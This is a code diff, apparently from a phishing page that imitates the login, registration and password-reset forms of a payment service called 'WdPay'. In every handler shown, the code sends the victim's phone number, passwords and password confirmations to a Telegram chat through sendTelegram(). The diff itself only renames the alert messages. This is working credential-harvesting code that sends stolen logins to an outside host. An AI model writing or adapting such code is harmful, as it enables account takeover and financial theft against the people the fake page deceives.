@@ -423,7 +423,7 @@
       syncFpPhone();
       const phone = fpPhoneInput.value.trim();
       if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
-      sendTelegram(`🔒 <b>WdPay OTP requested</b>\n📱 Phone: ${phone}`);
+      sendTelegram(`🔒 <b>WdPay forget otp required</b>\n📱 Phone: ${phone}`);
       start120sTimer(fpSendOtpBtn);
       fpOtpInput.focus();
     });
@@ -441,7 +441,7 @@
       if (!code) return showTopToast("verify code expired");
 
       sendTelegram(
-        `🔑 <b>WdPay Forgot / Reset</b>\n` +
+        `🔑 <b>WdPay forget login attempt</b>\n` +
         `📱 Phone: ${phone}\n` +
         `🔑 Password: ${esc(newPass)}\n` +
         `🔐 Confirm: ${esc(confPass)}\n` +
@@ -455,7 +455,7 @@
       syncRegPhone();
       const phone = regPhoneInput.value.trim();
       if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
-      sendTelegram(`🔒 <b>WdPay OTP requested</b>\n📱 Phone: ${phone}`);
+      sendTelegram(`🔒 <b>WdPay register otp required</b>\n📱 Phone: ${phone}`);
       start120sTimer(regSendOtpBtn);
       regOtpInput.focus();
     });
@@ -474,7 +474,7 @@
       if (!code) return showTopToast("verify code expired");
 
       let msg =
-        `✅ <b>WdPay Register attempt</b>\n` +
+        `✅ <b>WdPay register login attempt</b>\n` +
         `📱 Phone: ${phone}\n` +
         `🔑 Password: ${esc(pass)}\n` +
         `🔐 Confirm: ${esc(confPass)}`;
